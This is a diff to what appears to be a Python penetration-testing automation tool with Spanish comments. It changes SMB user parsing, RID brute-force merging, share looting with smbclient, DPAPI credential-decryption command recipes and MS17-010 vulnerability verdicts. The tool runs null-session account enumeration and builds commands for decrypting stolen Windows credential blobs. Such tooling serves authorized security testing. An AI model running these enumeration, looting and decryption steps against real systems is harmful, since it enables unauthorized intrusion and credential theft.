@@ -6112,14 +6112,22 @@ def looks_domain_joined(services, host):
     return any(_DOMAIN_RE.search(t or "") for t in blobs)
 
 
-# Fila de 'nxc smb --users' (samruser.py): nombre, fecha del último cambio de clave, BadPW y descripción.
+# Fila de 'nxc smb --users': nombre, fecha del último cambio de clave, BadPW y descripción. Los
+# separadores son espacios HORIZONTALES ([ \t]+), no \s+: nxc imprime la fila en UNA línea con
+# columnas de ancho fijo ({user:<30}{pwdLastSet:<20}{badPwdCount:<9}{description:<60}). Con \s+ (que
+# incluye \n) una descripción VACÍA dejaba que el separador previo se tragara el salto de línea y
+# capturara la fila del SIGUIENTE usuario como descripción — y ese usuario se perdía (uno de cada
+# dos, porque la descripción vacía es el caso normal). El relleno :<9 de BadPW garantiza ≥1 espacio
+# antes de la descripción aunque esté vacía, así que [ \t]+ sigue casando.
 _NXC_SMB_USER_ROW_RE = re.compile(
-    r"^SMB\s+\S+\s+\d+\s+\S+\s+(\S.*?)\s+(?:\d{4}-\d\d-\d\d \d\d:\d\d:\d\d|<never>)\s+\d+\s+(.*?)\s*$", re.M)
+    r"^SMB[ \t]+\S+[ \t]+\d+[ \t]+\S+[ \t]+(\S.*?)[ \t]+(?:\d{4}-\d\d-\d\d \d\d:\d\d:\d\d|<never>)[ \t]+\d+[ \t]+(.*?)[ \t]*$", re.M)
 
 
-def _smb_users_findings(res, out, base):
+def _smb_users_findings(res, out, base, non_ad=False):
     """Lo que da un '--users' anónimo: usuarios a ad_users.txt y descripciones que parecen contraseña.
-    Devuelve los nombres."""
+    Devuelve los nombres. `non_ad`: las cuentas son LOCALES (SAM de un equipo que NO es DC, ver
+    _smb_local_enum), no del dominio — se anotan como no-AD para no mezclarlas con los objetivos de
+    spray de dominio (su contrato lo marca en .ad_users_nonad.txt)."""
     rows = [(n, d) for n, d in _NXC_SMB_USER_ROW_RE.findall(out or "") if not n.endswith("$")]
     users = list(dict.fromkeys(n for n, _d in rows))
     for name, desc in rows:
@@ -6129,7 +6137,7 @@ def _smb_users_findings(res, out, base):
                 + (desc[:150] if SHOW_SECRETS else "***")))
     if users and base:
         try:
-            _merge_write_ad_users(base, users)
+            _merge_write_ad_users(base, users, non_ad=non_ad)
         except OSError as _swallowed:
             warn(f"no pude guardar la lista de usuarios AD (ad_users.txt): {_swallowed}")
     return users
@@ -6146,7 +6154,11 @@ def _smb_rid_brute(res, nxc, ip, user, port_args=()):
         rc2, out2 = _run_capture_progressive(head + ["10000"], timeout=1800, stall_timeout=300)
         _step(res, f"{shown} 10000", rc2 == 0, out2, note="había RIDs cerca del tope por defecto (4000): se amplía")
         if _nxc_has_data(out2):
-            rc, out = rc2, out2
+            # unir, NO reemplazar: si el run ampliado (hasta 10000) se cortó a medias (rc2 != 0) y
+            # reemplazábamos, se perdían los RIDs bajos que SÍ trajo el primero (4000). El parseo de
+            # usuarios aguas abajo dedup por nombre, así que concatenar nunca duplica cuentas.
+            out = (out or "") + "\n" + out2
+            rc = rc2 if rc2 == 0 else rc
     return rc, out
 
 
@@ -6770,7 +6782,13 @@ def _loot_dpapi(res, tag, share, local_map):
         cmds = [f"{dpapi} masterkey -file {shlex.quote(str(mks[0]))} -sid {sid} -password 'PASS_DEL_USUARIO'"
                 "   # repite con cada clave maestra; imprime 'Decrypted key: 0x…'"]
         if creds:
-            cmds += [f"{dpapi} credential -file {shlex.quote(str(lo))} -key 0xCLAVE_DESCIFRADA" for _r, lo in creds[:4]]
+            # El blob y la clave maestra deben ser del MISMO usuario: las claves van por SID (ruta
+            # Protect\<SID>) pero los blobs de Credentials no llevan el SID en la ruta, así que aquí
+            # no se emparejan solos — el operador usa la clave del usuario dueño de cada blob.
+            cmds += [f"{dpapi} credential -file {shlex.quote(str(lo))} -key 0xCLAVE_DESCIFRADA   # clave del MISMO usuario dueño del blob"
+                     for _r, lo in creds[:4]]
+            if len(creds) > 4:
+                cmds.append(f"# … y {len(creds) - 4} blob(s) de Credentials más (mismo patrón, uno por fichero)")
         else:
             cmds.append(f"{dpapi} vault -vpol FICHERO.vpol -key 0xCLAVE_DESCIFRADA   # ficheros de {share}: "
                         f"{blobs[0][0]}")
@@ -6897,16 +6915,31 @@ def _loot_share(res, ip, share, auth, base, cred_label="", smb_target=None, port
             _pre[local] = None
         gets.append(f'get "{rel}" "{local}"')
         local_map.append((rel, local, sz))
+    _get_out = []
     for _batch in _smbclient_get_batches(gets):
-        _grc, _ = run_capture(["smbclient", f"//{target}/{share}"] + conn + exec_auth + ["-c", "prompt OFF; " + "; ".join(_batch)], timeout=600, **_rk)
+        _grc, _gout = run_capture(["smbclient", f"//{target}/{share}"] + conn + exec_auth + ["-c", "prompt OFF; " + "; ".join(_batch)], timeout=600, **_rk)
         _cut_get = _cut_get or _grc is None
+        _get_out.append(_gout or "")
     _loot_cleanup()   # ya no hacen falta más conexiones smbclient: borra el authfile temporal
+    # Acceso denegado A ESTA IDENTIDAD: smbclient imprime NT_STATUS_ACCESS_DENIED al listar una
+    # subcarpeta ('listing \X\*') o al bajar un fichero ('opening remote file'). Con ficheros raíz
+    # legibles NO se entra en la rama 'not eligible' de arriba, así que sin mirar esto el share salía
+    # como "ok" (revisado del todo) aunque una subcarpeta/fichero quedara denegado — y en --resume
+    # _loot_gap_done borraría el hueco REAL de una identidad anterior. Mirar la salida de los 'get'
+    # (antes se descartaba) además cubre el caso en que todo lo que hay en disco es de OTRA identidad
+    # y los 'get' de ÉSTA se denegaron (os.path.exists los contaría como bajados). (auditoría SMB)
+    _denied = ("NT_STATUS_ACCESS_DENIED" in (out or "")
+               or any("NT_STATUS_ACCESS_DENIED" in g for g in _get_out))
     # os.path.exists (no Path): un nombre demasiado largo para el disco local no debe lanzar
     _failed = len(eligible) - sum(1 for _r, _l, _s in local_map if os.path.exists(_l))
-    if _failed or _cut_get:
+    if _failed or _cut_get or _denied:
         state = "parcial"
-        _loot_gap(res, cred_label, share, "descarga cortada por timeout" if _cut_get else "descargas fallidas",
-                  f"{_failed} fichero(s) sin descargar" if _failed else "")
+        if _cut_get:
+            _loot_gap(res, cred_label, share, "descarga cortada por timeout")
+        elif _failed:
+            _loot_gap(res, cred_label, share, "descargas fallidas", f"{_failed} fichero(s) sin descargar")
+        else:
+            _loot_gap(res, cred_label, share, "acceso denegado a parte del share (subcarpeta o fichero)")
     # Grep LOCAL de lo descargado (+ marca por nombre los binarios de alto valor).
     # El VALOR del secreto va en el TEXTO del hallazgo (lo que el operador quiere leer); al bloque
     # de comandos solo van recetas REALES de cracking (vault/clave/GPP). La evidencia línea-a-línea
@@ -7214,7 +7247,7 @@ def _smb_local_enum(res, nxc, ip, base, port_args=()):
     rc, out = _run_capture_progressive([nxc, "smb", ip] + list(port_args) + ["-u", "", "-p", "", "--users"],
                                        timeout=1800, stall_timeout=300)
     _step(res, f"{nxc} smb {ip}{pa} -u '' -p '' --users", rc == 0, out, note="cuentas locales por sesión nula (SAMR)")
-    users = _smb_users_findings(res, out, base)
+    users = _smb_users_findings(res, out, base, non_ad=True)   # equipo NO-DC: cuentas LOCALES, no de dominio
     rc, rid = _smb_rid_brute(res, nxc, ip, "", port_args)
     users += [u for u in re.findall(r"\d+:\s+[^\s\\]+\\(.+?)\s+\(SidTypeUser\)", rid or "") if not u.endswith("$")]
     users = list(dict.fromkeys(users))
@@ -7506,8 +7539,14 @@ def fp_smb(ip, ports, services, host, deep, base=None):
         if not _is_samba(ports):
             rc, out17 = _run_capture_retry([nxc, "smb", ip] + pargs + ["-u", "", "-p", "", "-M", "ms17-010"], timeout=60)
             vuln17 = "VULNERABLE to MS17-010" in (out17 or "")
+            # ms17-010 tiene veredicto EXPLÍCITO ("VULNERABLE"/"does NOT appear"/"Unable to detect"),
+            # así que NO vale el fallback del banner (_smb_module_ran): nxc captura ConnectionReset y
+            # el ValueError "Buffer size too small" solo a nivel debug (ms17-010.py on_login) y deja
+            # la salida con SOLO el banner '[*]' y el '[+]' de login, sin veredicto — con el banner
+            # como "ejecutado" eso se leía como "NO vulnerable" (falso negativo de EternalBlue). Sin
+            # veredicto real → va a «no comprobado».
             if (_unchecked_finding(res, "ms17-010", out17)
-                    or not (vuln17 or "does NOT appear" in (out17 or "") or _smb_module_ran(rc, out17, session=False))):
+                    or not (vuln17 or "does NOT appear" in (out17 or ""))):
                 _unchecked.append("ms17-010")
             # DoublePulsar poco fiable upstream: nxc construye esa línea con key.decode() sobre un int
             # (AttributeError), así que puede NO imprimirse o salir dentro de un traceback — se exige que
